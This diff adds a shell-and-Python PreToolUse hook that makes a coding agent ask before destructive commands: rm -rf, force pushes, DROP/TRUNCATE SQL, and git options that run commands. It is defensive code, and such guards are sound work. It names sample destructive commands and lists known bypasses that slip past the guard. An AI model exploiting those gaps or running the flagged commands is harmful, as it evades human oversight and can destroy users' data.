@@ -1,0 +1,2679 @@
+#!/usr/bin/env bash
+#
+# guard-bash.sh: PreToolUse guard for the Bash tool (agent-guard-ops plugin).
+#
+# It asks before the riskiest operations and lets everyday work run without a prompt: irreversible deletion, takeover
+# of the host or of the guards themselves, secrets leaving the machine. Everything it cannot see is dangerous goes to
+# the permission rules and the auto-mode classifier, because a guard that asks on every `$(...)` is approved blindly,
+# which protects nothing. So ASK_ON_UNREADABLE below is False.
+# Not modelled: what a script FILE does once it runs, functions and aliases defined earlier in the session, variables
+# set earlier in the same command line.
+#
+# WHAT THIS IS. A best-effort TRIPWIRE for the agent's own commands, not a sandbox: it makes the agent stop and ask
+# before the common destructive ones (force pushes, `rm -rf`, volume deletes, `pkill`). Claude Code's permission rules
+# (`permissions` in settings.json) are the real boundary. Where it cannot read a command reliably it does not try to
+# parse deeper. Known residuals, accepted (the guard does not claim to close them): a download piped into a shell, variables used as
+# arguments or program words it cannot expand, `ssh host '...'` (the remote command is a string), git aliases
+# (`git config alias.x`), arithmetic evaluation and escape decoding that run text through a variable (`[[ ... -eq ... ]]`,
+# `declare -i`, `((...))`, `test -v`, an escaped `\$` or `\(`, the decoding of `printf` and `read`), and whatever a
+# script file does once it runs. Do not rely on this file for any of those: the permission rules are the boundary.
+#
+# HOST VALUES come from the plugin's userConfig, which Claude Code exports to the hook as CLAUDE_PLUGIN_OPTION_<KEY>:
+#   production_paths   extra paths whose writes ask, beyond the built-in system ones
+#   trusted_domains    domain suffixes a key may be sent to
+#   trusted_api_hosts  exact API hosts a key may be sent to (a DELETE on one of them asks)
+#   long_running_hours a container up longer than this counts as production (default 6)
+# A list arrives as a JSON array or as a comma or newline separated text; both are read (option_list below).
+#
+# Wired from hooks/hooks.json: a PreToolUse hook with the matcher `Bash`.
+#
+# Why it tokenizes instead of matching text: a first version matched with a single
+# `grep -E` over the RAW command string. A fixed-substring/regex match on raw text
+# is exactly as strong as its ability to predict every spelling of a command, and
+# it does not: extra whitespace (`down  -v`), a tab, a quoted flag (`"-v"`), `--force`
+# spelled `--force-with-lease`, `-f`/`-r` bundled or reordered (`-fr`, `-r -f`),
+# `+refspec` force-pushes, `--volumes` instead of `-v`, and so on all slipped
+# through — because none of those change what the SHELL does with the command,
+# only how it looks as a string. Fixing individual spellings is whack-a-mole;
+# the actual fix is to stop pattern-matching text and instead TOKENIZE the
+# command the way a shell would (Python's `shlex`) and inspect the resulting
+# argv, which collapses whitespace/quoting variants for free and lets flag
+# detection be per-character (bundled short options) instead of per-substring.
+#
+# This script is deliberately NOT `set -e`: every failure path below ends by
+# calling `ask_json` and exiting 0. Claude Code's PreToolUse contract has
+# exactly one way to hard-block (exit 2) and treats every OTHER nonzero exit
+# as a non-blocking error that lets the tool call proceed regardless — so a
+# bare crash here is a silent ALLOW of whatever command triggered it, which is
+# worse than doing nothing. `ask` (not `deny`) is used throughout instead of
+# exit 2 because a hard block cannot be overridden even by a user who explicitly
+# wants to proceed, while
+# `permissionDecision: "ask"` (https://code.claude.com/docs/en/hooks,
+# "PreToolUse decision control") routes the decision to the user instead of
+# deciding it unilaterally in either direction. It is also the fail-safe
+# default for every internal error this script can hit (malformed JSON, no
+# python3, a segment shlex can't parse) — "ask", never silent-allow.
+#
+# jq is intentionally NOT used. The previous version's jq/python split existed
+# only to extract one JSON field; this version needs Python's `shlex` for the
+# actual analysis regardless, so there is nothing left for jq to do that
+# python3 doesn't already have to do anyway.
+set -uo pipefail
+
+# Read the WHOLE hook payload up front, once, with `cat` into a variable —
+# never `echo "$x" | grep`: with `pipefail` a large command can hit a SIGPIPE on the
+# writer side of the pipe before the reader has consumed all of it, which lets
+# the command through unevaluated. `cat` fully drains stdin into `input`
+# before anything inspects it, and the herestring below (`<<<`) hands python3
+# the complete buffered value the same way — no partial-read window either side.
+input="$(cat)"
+
+# The one failure-safe response, used for "no python3", "bad JSON", "couldn't
+# parse this part of the command", AND every genuine dangerous-command match.
+# Kept dependency-free (no jq, no python3) so it works even when the reason
+# THIS is being called is that python3 itself is unavailable.
+ask_json() {
+  local reason="$1"
+  local escaped="${reason//\\/\\\\}"
+  escaped="${escaped//\"/\\\"}"
+  printf '{"hookSpecificOutput":{"hookEventName":"PreToolUse","permissionDecision":"ask","permissionDecisionReason":"%s"}}\n' "$escaped"
+}
+
+# The system Python by its full path, not whatever `python3` means in this directory: it can be a pyenv shim, and a
+# project whose .python-version names a version that is not installed makes the shim exit 1, so the guard failed and
+# asked on every command there. PATH is only the fallback.
+PY=/usr/bin/python3
+[ -x "$PY" ] || PY="$(command -v python3 2>/dev/null || true)"
+if [ -z "$PY" ]; then
+  ask_json "guard-bash.sh: python3 is not on PATH, so this command could not be analyzed safely — approve manually if you trust it."
+  exit 0
+fi
+
+# The analysis itself, as a `-c` argument string (captured from a heredoc into
+# a variable first) rather than fed via stdin, so stdin stays free for the
+# `<<<"$input"` herestring below — the script needs BOTH a multi-line program
+# and runtime input, and a process has only one stdin.
+py_script="$(cat <<'PYEOF'
+import ipaddress
+import json
+import os
+import re
+import shlex
+import subprocess
+import sys
+
+# The directory the command runs in (the hook payload's `cwd`, then every `cd`); set in main().
+CWD = None
+
+# A guard that asks on every command it cannot fully read ($(...), subshells, eval, unusual quoting) gets approved
+# blindly. This one asks only on what it can SEE is dangerous and leaves the rest to the auto-mode classifier.
+ASK_ON_UNREADABLE = False
+
+# -- the plugin's userConfig, as Claude Code exports it: CLAUDE_PLUGIN_OPTION_<KEY> ------------------------------------
+# The documented way to read a value is that variable; how a list is spelled in it is not documented, so both
+# spellings are read: a JSON array (["/a","/b"]) and a plain text split on commas and newlines. Nothing here may raise:
+# a value that cannot be read is an empty list (the built-in defaults still apply), never a crash of the guard.
+def option_raw(key):
+    return os.environ.get("CLAUDE_PLUGIN_OPTION_" + key.upper(), "")
+
+
+def option_list(key):
+    raw = option_raw(key).strip()
+    if not raw:
+        return []
+    if raw[0] in "[\"":
+        try:
+            data = json.loads(raw)
+        except ValueError:
+            data = None
+        if isinstance(data, list):
+            return [str(x).strip() for x in data if isinstance(x, (str, int, float)) and str(x).strip()]
+        if isinstance(data, str):
+            return [data.strip()] if data.strip() else []
+    return [x.strip() for x in re.split(r"[,\n]", raw) if x.strip()]
+
+
+def home_dirs():
+    """The home directories whose dot-files are guarded: $HOME, the account's own home, and the superuser's."""
+    out = []
+    candidates = [os.environ.get("HOME")]
+    try:
+        import pwd
+        candidates.append(pwd.getpwuid(os.getuid()).pw_dir)
+    except Exception:
+        pass
+    candidates.append("/" + "root")
+    for h in candidates:
+        if h and h.startswith("/"):
+            h = os.path.normpath(h)
+            if h != "/" and h not in out:
+                out.append(h)
+    return out
+
+
+HOMES = home_dirs()
+HOME = HOMES[0] if HOMES else "/"
+
+
+def config_dirs():
+    """Where Claude Code keeps its settings, plugins and hooks when CLAUDE_CONFIG_DIR moves them out of the home."""
+    d = os.environ.get("CLAUDE_CONFIG_DIR", "")
+    if d.startswith("~"):
+        d = HOME + d[1:]
+    if d.startswith("/") and os.path.normpath(d) != "/":
+        return [os.path.normpath(d)]
+    return []
+
+
+def option_paths(key):
+    """Absolute paths (or ~/...) from an option, normalised, without a trailing slash. A relative item, `/` and an
+    empty one are dropped: they are not a place on this host."""
+    out = []
+    for item in option_list(key):
+        if item.startswith("~"):
+            item = HOME + item[1:]
+        if not item.startswith("/"):
+            continue
+        item = os.path.normpath(item)
+        if item != "/" and item not in out:
+            out.append(item)
+    return out
+
+
+def option_hosts(key):
+    """Host names or domain suffixes from an option: lower case, no scheme, path or port, no leading `*.` or dot."""
+    out = []
+    for item in option_list(key):
+        h = re.sub(r"^[a-z][a-z0-9+.-]*://", "", item.lower())
+        h = h.split("/", 1)[0].split("?", 1)[0]
+        h = h.rsplit("@", 1)[-1]
+        if not h.startswith("["):
+            h = h.split(":", 1)[0]
+        h = h.lstrip("*").strip(".")
+        if h and h not in out:
+            out.append(h)
+    return out
+
+
+def long_running_seconds():
+    """`long_running_hours` in seconds; 6 hours when the value is missing, not a number, zero or negative."""
+    try:
+        hours = float(option_raw("long_running_hours").strip())
+    except ValueError:
+        hours = 6.0
+    if not (0 < hours < 1e6):
+        hours = 6.0
+    return hours * 3600
+
+
+def hours_text(seconds):
+    hours = seconds / 3600
+    return "{:g}".format(round(hours, 2))
+
+
+
+def emit(obj):
+    print(json.dumps(obj))
+
+
+def ask(reason):
+    emit({
+        "hookSpecificOutput": {
+            "hookEventName": "PreToolUse",
+            "permissionDecision": "ask",
+            "permissionDecisionReason": reason,
+        }
+    })
+
+
+def allow():
+    # {} is NOT an explicit/unconditional allow. Per
+    # code.claude.com/en/agent-sdk/hooks ("Modified input not applied"):
+    # "Omitting permissionDecision is fine: the modified input still applies
+    # through the NORMAL PERMISSION EVALUATION." Omitting the field (which is
+    # what {} does) means "this hook has no decision", not "force-allow" — the
+    # command still has to pass `permissions.allow`/`ask`/`deny` in
+    # settings.json afterward like any other command. For a command this hook
+    # judged safe that ALSO happens to match nothing in `permissions.allow`,
+    # the user still gets a normal approval prompt; {} only guarantees this
+    # hook itself won't be the reason a safe command gets blocked or asked.
+    emit({})
+
+
+def split_segments(command):
+    """Split on unquoted &&, ||, ;, |, & and newlines, tracking quote state by
+    hand so an operator character INSIDE a quoted string (a commit message, a
+    SQL string passed to psql -c) never causes a false split: a `git commit -m "<a destructive command>"` is one
+    segment whose argv ends in the message, not two segments where the quoted command runs on its own.
+
+    Returns a list of (operator_before, text) pairs — the operator that
+    PRECEDES each segment (None for the first) — so a caller can tell "this
+    segment's stdin came from a pipe" (operator_before == "|") apart from
+    "this segment is just the next command in a && chain", which matters for
+    detecting SQL piped into a database client's stdin rather than passed on
+    its command line."""
+    segments = []
+    current = []
+    pending_op = None
+    i = 0
+    n = len(command)
+    quote = None
+    while i < n:
+        ch = command[i]
+        if quote:
+            # Backslash-newline inside double quotes is a line continuation:
+            # the shell drops BOTH characters (`"--upl\<NL>oad-pack"` is
+            # `--upload-pack`), while shlex would keep them and hide the option.
+            if quote == '"' and ch == "\\" and command[i + 1:i + 2] == "\n":
+                i += 2
+                continue
+            current.append(ch)
+            if ch == quote:
+                quote = None
+            elif quote == '"' and ch == "\\" and i + 1 < n:
+                current.append(command[i + 1])
+                i += 1
+            i += 1
+            continue
+        if ch in ("'", '"'):
+            quote = ch
+            current.append(ch)
+            i += 1
+            continue
+        if ch == "\\" and i + 1 < n:
+            # Unquoted backslash-newline: a line continuation, removed by the
+            # shell before it splits words (`git fetch \<NL>--upload-pack=…`).
+            # Handled HERE, per character, and not by a global replace of
+            # "\\\n": in `echo \\<NL>git push -f` the first backslash escapes
+            # the second, the newline is a real separator, and a global replace
+            # would glue the two commands into one segment nobody checks.
+            if command[i + 1] != "\n":
+                current.append(ch)
+                current.append(command[i + 1])
+            i += 2
+            continue
+        two = command[i:i + 2]
+        if two in ("&&", "||"):
+            segments.append((pending_op, "".join(current)))
+            current = []
+            pending_op = two
+            i += 2
+            continue
+        if ch in (";", "|", "&", "\n"):
+            segments.append((pending_op, "".join(current)))
+            current = []
+            pending_op = ch
+            i += 1
+            continue
+        current.append(ch)
+        i += 1
+    segments.append((pending_op, "".join(current)))
+    return [(op, s.strip()) for op, s in segments if s.strip()]
+
+
+SQL_DANGER_RE = re.compile(
+    r"\bdrop\s+table\b|\bdrop\s+database\b|\btruncate\b", re.I
+)
+
+
+def check_sql_piped_into_psql(segments):
+    """`echo 'DROP TABLE calls;' | psql crm` never puts the SQL on psql's
+    OWN argv — check_psql_sql (which only looks at -c/--command) cannot see
+    it. When a segment's operator-before is a bare "|" and its program is
+    psql, the SQL is whatever text the PRECEDING segment in the pipeline
+    produces; inspect that segment's raw text for the same DROP/TRUNCATE
+    pattern instead."""
+    for idx, (op, text) in enumerate(segments):
+        if op != "|":
+            continue
+        try:
+            tokens = shlex.split(text, posix=True)
+        except ValueError:
+            continue
+        if not tokens or tokens[0].rsplit("/", 1)[-1] != "psql":
+            continue
+        prev_text = segments[idx - 1][1] if idx > 0 else ""
+        if SQL_DANGER_RE.search(prev_text):
+            return "SQL piped into psql looks like DROP/TRUNCATE: {!r} | {!r}".format(
+                prev_text, text
+            )
+    return None
+
+
+def is_(tok, *names):
+    return tok.lower() in names
+
+
+class Unsafe(Exception):
+    """Raised where the text of a command cannot be read reliably (the shell builds or runs part of it one level
+    down). The caller turns it into an `ask`: fail closed, never a silent allow."""
+
+
+# After a `#` that is not inside single quotes: a substitution, a group, a brace or a parameter expansion. Inside
+# `${…}`, `[[ ]]` and arithmetic the shell does not read that `#` as the start of a comment, so the comment-skipping
+# below and the shell can disagree about what follows it. The guard does not try to parse deeper: it asks.
+HASH_REASON = "a # followed later by a substitution, group, brace or ${…} (a comment, or a part of an expansion?)"
+AFTER_HASH_RE = re.compile(r"\$\(|\$\{|`|\(|\{")
+
+
+def expansion_reason(text):
+    """Why the shell would run something this guard cannot see in `text`, or None. A scan that tracks quotes the
+    way the shell does: inside single quotes nothing is special; inside double quotes `$(` and a backtick still
+    run a command; unquoted, a backtick or ANY `(` does (`$(…)`, `<(…)`, `>(…)`, a `(…)` subshell, `f() {…}`),
+    and `#` at the start of a word begins a comment. A backslash escapes the next character in both places.
+    Plain parentheses in a double-quoted commit subject (`fix(parser): …`) are literal and pass.
+
+    One simple rule comes first and is NOT quote-aware (a coarse net, not a proof): the RAW text containing `$(`, a backtick, `<(` or `>(`
+    anywhere, single quotes included, asks. A builtin (`let`, `declare`, `printf -v`, `read`, `test -v`, `[[ -v`,
+    `compgen`, `mapfile -C`…) evaluates an array subscript or a callback INSIDE a quoted word, so "quoted" is no
+    proof that the text is inert, and chasing each builtin is whack-a-mole. We accept the extra confirmations, and the
+    residuals listed at the head of this file."""
+    for needle, what in (("$(", "a $(…)"), ("`", "a backtick"), ("<(", "a <(…)"), (">(", "a >(…)")):
+        if needle in text:
+            return "{} anywhere in the text (single quotes included: a builtin may evaluate a quoted word)".format(what)
+    i = 0
+    n = len(text)
+    state = None
+    while i < n:
+        ch = text[i]
+        if state == "'":
+            if ch == "'":
+                state = None
+            i += 1
+            continue
+        if state == '"':
+            if ch == "\\":
+                i += 2
+                continue
+            if ch == '"':
+                state = None
+            elif ch == "`":
+                return "a backtick command substitution"
+            elif ch == "$" and text[i + 1:i + 2] == "(":
+                return "a $(…) command substitution"
+            elif ch == "#" and AFTER_HASH_RE.search(text, i + 1):
+                return HASH_REASON
+            i += 1
+            continue
+        if ch == "\\":
+            i += 2
+            continue
+        if ch == "'":
+            state = "'"
+        elif ch == '"':
+            state = '"'
+        elif ch == "`":
+            return "a backtick command substitution"
+        elif ch == "(":
+            return "a ( … ) substitution, subshell or function body"
+        elif ch == "#" and AFTER_HASH_RE.search(text, i + 1):
+            return HASH_REASON
+        elif ch == "#" and (i == 0 or text[i - 1] in " \t\n;&|"):
+            j = text.find("\n", i)
+            i = n if j < 0 else j
+            continue
+        i += 1
+    return None
+
+
+def program_name(tok):
+    """The one name every check compares: the basename of the program word, without the leading backslash that
+    bypasses an alias (`\\rm`). Applied once, AFTER the wrappers are stripped, so `/usr/bin/rm`, `\\rm` and
+    `command rm` are all `rm`."""
+    return tok.lstrip("\\").rsplit("/", 1)[-1]
+
+
+def check_psql_sql(tokens):
+    """DROP TABLE / DROP DATABASE / TRUNCATE inside a `psql -c`/`--command`
+    argument, case-insensitive. Scoped to psql's own SQL-carrying flag — NOT a
+    blanket scan of every token, so an unrelated command that merely mentions
+    "truncate" in a comment or a commit message is never touched."""
+    if not tokens:
+        return None
+    prog = tokens[0].rsplit("/", 1)[-1]
+    if prog != "psql":
+        return None
+    for i, tok in enumerate(tokens):
+        sql = None
+        if tok in ("-c", "--command") and i + 1 < len(tokens):
+            sql = tokens[i + 1]
+        elif tok.startswith("--command="):
+            sql = tok.split("=", 1)[1]
+        if sql is None:
+            continue
+        if SQL_DANGER_RE.search(sql):
+            return "psql runs SQL that looks like DROP/TRUNCATE: {!r}".format(sql)
+    return None
+
+
+# -- the wrappers Claude Code strips before matching allow rules ----------------
+# code.claude.com/docs/en/permissions ("Wrappers"): `timeout`, `time`, `nice`,
+# `nohup`, `stdbuf`, `command`, `builtin`, `noglob`, bare `xargs` and a leading
+# assignment of a known-safe env var are removed before a Bash rule is matched,
+# so `timeout 30 git fetch --upload-pack=…` IS auto-allowed by
+# `Bash(git fetch *)`. The checks below must see the same inner command.
+ASSIGNMENT_RE = re.compile(r"^[A-Za-z_][A-Za-z0-9_]*=")
+
+
+def skip_options(t, with_value=()):
+    """Drop a wrapper's leading options, and the value of each option named in
+    `with_value`. `--` ends the options and is dropped too: before the final
+    that, `command -- git fetch --upload-pack=…` left `--` as "the program",
+    so the git checks below never saw git at all."""
+    while t and t[0].startswith("-"):
+        if t[0] == "--":
+            return t[1:]
+        t = t[2:] if t[0] in with_value else t[1:]
+    return t
+
+
+# Words the shell puts in front of the next command (`if true; then rm …`, `for … do rm …`, `! rm …`): the command
+# that runs is the one behind them.
+RESERVED_PREFIXES = ("then", "else", "elif", "do", "if", "while", "until", "!")
+
+# xargs options (GNU findutils): flags, options that take a value, and options with an optional ATTACHED value.
+XARGS_SHORT_FLAGS = "0oprtx"
+XARGS_SHORT_VALUE = "IndLPsaE"
+XARGS_SHORT_OPTIONAL = "ile"
+XARGS_LONG_FLAGS = ("null", "open-tty", "interactive", "no-run-if-empty", "verbose", "exit", "show-limits",
+                    "version", "help")
+XARGS_LONG_VALUE = ("delimiter", "arg-file", "max-args", "max-procs", "max-chars", "process-slot-var")
+XARGS_LONG_OPTIONAL = ("replace", "eof", "max-lines")
+
+
+def strip_xargs(t):
+    """`t` starts with xargs; return the tokens of the command xargs runs. An option this parser does not know
+    cannot be skipped reliably, so it is Unsafe."""
+    i = 1
+    while i < len(t) and t[i].startswith("-") and t[i] != "-":
+        tok = t[i]
+        if tok == "--":
+            i += 1
+            break
+        if tok.startswith("--"):
+            name = tok[2:].split("=", 1)[0]
+            matches = [f for f in XARGS_LONG_FLAGS + XARGS_LONG_VALUE + XARGS_LONG_OPTIONAL if f.startswith(name)]
+            if not name or not matches:
+                raise Unsafe("xargs option {!r} is not modelled by this guard".format(tok))
+            if all(m in XARGS_LONG_VALUE for m in matches):
+                i += 1 if "=" in tok else 2
+            elif all(m in XARGS_LONG_FLAGS + XARGS_LONG_OPTIONAL for m in matches):
+                i += 1
+            else:
+                raise Unsafe("xargs option {!r} is ambiguous for this guard".format(tok))
+            continue
+        i += 1
+        for pos, ch in enumerate(tok[1:], start=1):
+            if ch in XARGS_SHORT_FLAGS:
+                continue
+            if ch in XARGS_SHORT_VALUE:
+                if pos == len(tok) - 1:
+                    i += 1  # the value is the NEXT token
+                break
+            if ch in XARGS_SHORT_OPTIONAL:
+                break
+            raise Unsafe("xargs option {!r} is not modelled by this guard".format(tok))
+    return t[i:]
+
+
+def strip_modelled_options(t, name, short_flags, short_value, long_flags, long_value, run_text_reason=None):
+    """`t` starts with the wrapper `name` (env, sudo). Return the tokens after ITS options, or raise Unsafe for an
+    option this guard does not model. Short options come in clusters (`-nu root`, `-uroot`): flags in `short_flags`
+    are skipped, a letter of `short_value` takes the rest of the token or, when nothing is attached, the NEXT token.
+    Long options match by unique prefix (getopt_long), `=value` attached or the value as the next token for
+    `long_value`. `run_text_reason` (a function of the option, or None) names the options that run a text as a
+    command (`env -S`, `sudo -s`): those are Unsafe too. An option that is not modelled cannot be skipped
+    reliably, because the value it may take would then be read as the program: ask."""
+    i = 1
+    while i < len(t) and t[i].startswith("-"):
+        tok = t[i]
+        if tok == "-":
+            i += 1  # env spells -i as a lone "-"; sudo does not take it, and an unmodelled "-" there is no program either
+            if name != "env":
+                raise Unsafe("{} option '-' is not modelled by this guard".format(name))
+            continue
+        if tok == "--":
+            return t[i + 1:]
+        if tok.startswith("--"):
+            opt = tok[2:].split("=", 1)[0]
+            matches = [f for f in long_flags + long_value if opt and f.startswith(opt)]
+            if run_text_reason and run_text_reason("--" + opt, matches):
+                raise Unsafe("{} {}: runs a command line this guard cannot read".format(name, tok))
+            # No match, or a prefix that fits a flag and a value-taking option alike: not modelled.
+            if not matches or not (all(m in long_value for m in matches) or all(m in long_flags for m in matches)):
+                raise Unsafe("{} option {!r} is not modelled by this guard".format(name, tok))
+            takes_value = matches[0] in long_value
+            i += 1 if (not takes_value or "=" in tok) else 2
+            continue
+        i += 1
+        for pos, ch in enumerate(tok[1:], start=1):
+            if run_text_reason and run_text_reason("-" + ch, None):
+                raise Unsafe("{} {}: runs a command line this guard cannot read".format(name, tok))
+            if ch in short_flags:
+                continue
+            if ch in short_value:
+                if pos == len(tok) - 1:
+                    i += 1  # the value is the NEXT token
+                break
+            raise Unsafe("{} option {!r} is not modelled by this guard".format(name, tok))
+    return t[i:]
+
+
+ENV_SHORT_FLAGS = "i0v"
+ENV_SHORT_VALUE = "uC"
+ENV_LONG_FLAGS = ("ignore-environment", "null", "debug")
+ENV_LONG_VALUE = ("unset", "chdir")
+
+SUDO_SHORT_FLAGS = "AbEHknPS"
+SUDO_SHORT_VALUE = "ughpCDRTUrt"
+SUDO_LONG_FLAGS = ("askpass", "background", "preserve-env", "set-home", "reset-timestamp", "non-interactive",
+                   "preserve-groups", "stdin", "remove-timestamp")
+SUDO_LONG_VALUE = ("user", "group", "host", "prompt", "chdir", "chroot", "role", "type", "other-user",
+                   "close-from", "command-timeout")
+
+
+def env_runs_text(opt, matches):
+    """`env -S` / `--split-string` splits ONE argument into a command line: `env -S 'rm -rf x'` runs rm."""
+    if matches is None:
+        return opt == "-S"
+    return opt != "--" and "split-string".startswith(opt[2:]) and bool(opt[2:])
+
+
+def sudo_runs_text(opt, matches):
+    """`sudo -s` / `-i` / `--shell` / `--login` run a shell with a command string this guard cannot read."""
+    if matches is None:
+        return opt in ("-s", "-i")
+    name = opt[2:]
+    return bool(name) and ("shell".startswith(name) or "login".startswith(name))
+
+
+def strip_env(t):
+    return strip_modelled_options(t, "env", ENV_SHORT_FLAGS, ENV_SHORT_VALUE, ENV_LONG_FLAGS, ENV_LONG_VALUE, env_runs_text)
+
+
+def strip_sudo(t):
+    return strip_modelled_options(t, "sudo", SUDO_SHORT_FLAGS, SUDO_SHORT_VALUE, SUDO_LONG_FLAGS, SUDO_LONG_VALUE, sudo_runs_text)
+
+
+def strip_wrappers(tokens):
+    t = list(tokens)
+    while t:
+        prog = t[0].rsplit("/", 1)[-1]
+        if ASSIGNMENT_RE.match(t[0]):
+            t = t[1:]
+        elif t[0] in RESERVED_PREFIXES:
+            t = t[1:]
+        elif prog in ("nohup", "noglob", "builtin"):
+            t = t[1:]
+            if t and t[0] == "--":
+                t = t[1:]
+        elif prog == "command":
+            opts = []
+            for tok in t[1:]:
+                if tok == "--" or not tok.startswith("-"):
+                    break
+                opts.append(tok)
+            if any("v" in o or "V" in o for o in opts):
+                break  # the query form looks a command up, it runs nothing
+            t = skip_options(t[1:])
+        elif prog == "time":
+            t = skip_options(t[1:], ("-f", "-o", "--format", "--output"))
+        elif prog == "nice":
+            t = skip_options(t[1:], ("-n", "--adjustment"))
+        elif prog == "timeout":
+            t = skip_options(t[1:], ("-k", "-s", "--kill-after", "--signal"))
+            t = t[1:]  # the DURATION
+        elif prog == "stdbuf":
+            t = skip_options(t[1:], ("-i", "-o", "-e", "--input", "--output", "--error"))
+        elif prog == "sudo":
+            # sudo runs the rest as another user: its options (and the value of the ones that take one) come off first;
+            # `-s`/`-i`/`--shell`/`--login` run a shell with a command string, and an option it does not model is not skipped.
+            t = strip_sudo(t)
+        elif prog == "env":
+            t = strip_env(t)
+        elif prog == "xargs":
+            t = strip_xargs(t)
+        else:
+            break
+    return t
+
+
+# git's global options that take their value as the NEXT token; the
+# subcommand is the first non-option token after them (`git -C <dir> fetch`).
+GIT_GLOBAL_OPTS_WITH_VALUE = (
+    "-C", "-c", "--git-dir", "--work-tree", "--namespace", "--super-prefix", "--config-env",
+)
+
+
+def git_subcommand(tokens):
+    if not tokens or tokens[0].rsplit("/", 1)[-1] != "git":
+        return None, []
+    i = 1
+    while i < len(tokens):
+        tok = tokens[i]
+        if tok in GIT_GLOBAL_OPTS_WITH_VALUE:
+            i += 2
+        elif tok.startswith("-"):
+            i += 1
+        else:
+            return tok, tokens[i + 1:]
+    return None, []
+
+
+def names_long_option(tok, *full_names):
+    """True when `tok` is `--<name>` or `--<name>=…` and <name> is one of
+    `full_names` or an abbreviation of it: git's parse-options accepts any
+    unambiguous prefix (`git fetch --upl=<cmd>` runs <cmd>, measured on git
+    2.34). An ambiguous prefix only makes git fail, so asking on it is free."""
+    if not tok.startswith("--") or len(tok) <= 2:
+        return False
+    name = tok[2:].split("=", 1)[0]
+    return bool(name) and any(full.startswith(name) for full in full_names)
+
+
+def short_cluster_has(tok, letter, value_letters):
+    """True when the short-option cluster `tok` (`-u`, `-qu`, `-ucmd`, `-ko`)
+    contains `letter` as an option. Scanning stops at the first option that
+    takes a value (`value_letters`), because the rest of the token is that
+    value: `git clone -bufix` is `-b ufix`, not `-u`."""
+    if not tok.startswith("-") or tok.startswith("--") or len(tok) < 2:
+        return False
+    for ch in tok[1:]:
+        if ch == letter:
+            return True
+        if ch in value_letters:
+            return False
+    return False
+
+
+# subcommand -> (long options whose value git RUNS as a command, the short
+# letter for the same option or None, short letters that take a value).
+# Measured on git 2.34.1: each listed spelling executed its value;
+# `git fetch -u` is --update-head-ok (no value) and `git fetch --exec` is
+# rejected, so neither is listed.
+GIT_EXEC_OPTIONS = {
+    "fetch": (("upload-pack",), None, ""),
+    "pull": (("upload-pack",), None, ""),
+    "ls-remote": (("upload-pack", "exec"), None, ""),
+    "clone": (("upload-pack",), "u", "jobcu"),
+    "archive": (("exec",), None, ""),
+}
+
+# Short options of diff/log/show/format-patch that take an attached value, so
+# a cluster such as `-Sfoo` is not read as containing `-o`.
+GIT_DIFF_VALUE_LETTERS = "SGOUlInLXv"
+
+
+# `$'…'` (ANSI-C) and `$"…"` (locale) quoting: shlex has no notion of either,
+# so `git fetch $'--upload-pack=…'` tokenizes to `$--upload-pack=…` and no check
+# recognises the option the shell will pass. Matched on the raw text, quoted or
+# not — a `$'` inside `"$(…)"` is still ANSI-C quoting to the shell — at the
+# price of also asking on a literal `$'` such as `grep 'x$'`.
+DOLLAR_QUOTE_RE = re.compile(r"\$['\"]")
+
+
+DOCKER_PRUNE_OBJECTS = ("image", "container", "network", "builder", "buildx", "system", "volume")
+# docker's global options that take their value as the NEXT token.
+DOCKER_GLOBAL_OPTS_WITH_VALUE = (
+    "-H", "--host", "-c", "--context", "-l", "--log-level", "--config",
+    "--tlscacert", "--tlscert", "--tlskey",
+)
+
+
+def docker_args(tokens):
+    """The words after `docker` and its global options (`docker -H host image prune` -> image prune)."""
+    i = 1
+    while i < len(tokens):
+        tok = tokens[i]
+        if tok in DOCKER_GLOBAL_OPTS_WITH_VALUE:
+            i += 2
+        elif tok.startswith("-"):
+            i += 1
+        else:
+            return tokens[i:]
+    return []
+
+
+PUSH_OPTS_WITH_VALUE = ("-o", "--push-option", "--repo", "--receive-pack", "--exec")
+
+
+def push_destinations(args):
+    """Destination branch names of `git push <args>`, or None for --all (every branch).
+    The first positional is the remote; the rest are refspecs `[+]src[:dst]`, whose destination is the
+    part after the last colon (the whole refspec without one), minus a `refs/heads/` prefix."""
+    positional = []
+    i = 0
+    while i < len(args):
+        tok = args[i]
+        if tok == "--":
+            positional.extend(args[i + 1:])
+            break
+        if tok in PUSH_OPTS_WITH_VALUE:
+            i += 2
+            continue
+        if tok == "--all":
+            return None
+        if not tok.startswith("-"):
+            positional.append(tok)
+        i += 1
+    dests = []
+    for spec in positional[1:]:
+        spec = spec.lstrip("+")
+        dest = spec.rsplit(":", 1)[-1]
+        if dest == "@":  # git reads a lone @ as HEAD
+            dest = "HEAD"
+        # git's DWIM: refs/heads/main, heads/main and refs/main all name the branch main 
+        for prefix in ("refs/heads/", "heads/", "refs/"):
+            if dest.startswith(prefix):
+                dest = dest[len(prefix):]
+                break
+        dests.append(dest)
+    return dests
+
+
+def add_paths(args):
+    """The pathspecs of `git add <args>`: every non-option word, and everything after `--`."""
+    paths = []
+    for i, tok in enumerate(args):
+        if tok == "--":
+            paths.extend(args[i + 1:])
+            break
+        if not tok.startswith("-"):
+            paths.append(tok)
+    return paths
+
+
+def check_segment(raw_segment, depth=0):
+    why = expansion_reason(raw_segment) if ASK_ON_UNREADABLE else None
+    if why:
+        return "{} runs a command this guard cannot read: {!r}".format(why, raw_segment)
+    if ASK_ON_UNREADABLE and DOLLAR_QUOTE_RE.search(raw_segment):
+        return (
+            "$'…' / $\"…\" quoting is not modelled by this guard, so what the "
+            "command passes cannot be checked: {!r}".format(raw_segment)
+        )
+    try:
+        tokens = shlex.split(raw_segment, posix=True)
+    except ValueError as exc:
+        # Unbalanced quotes or a trailing escape — we cannot safely reason
+        # about what this actually runs, so treat it as suspicious rather
+        # than silently letting it through unexamined.
+        if not ASK_ON_UNREADABLE:
+            return None
+        return "could not safely parse part of the command ({}): {!r}".format(
+            exc, raw_segment
+        )
+    via_xargs = any(program_name(t) == "xargs" for t in tokens[:-1])
+    raw_tokens = tokens  # with the wrappers and the NAME=value prefix still on: check_self reads GH_REPO from them
+    try:
+        tokens = strip_wrappers(tokens)
+    except Unsafe as exc:
+        return "{}: {!r}".format(exc, raw_segment) if ASK_ON_UNREADABLE else None
+    if not tokens:
+        return None
+    # ONE program name for every check below: basename, no alias-bypassing backslash. The wrappers are gone
+    # already (`command rm`, `timeout 5 /usr/bin/rm`), so `rm`, `/usr/bin/rm`, `\\rm` and `command rm` are the same.
+    word = tokens[0]
+    prog0 = program_name(word)
+    tokens[0] = prog0
+    # The command word itself is computed by the shell (`rm${IFS}-rf`, `r?`, `~/x`), or starts a group or
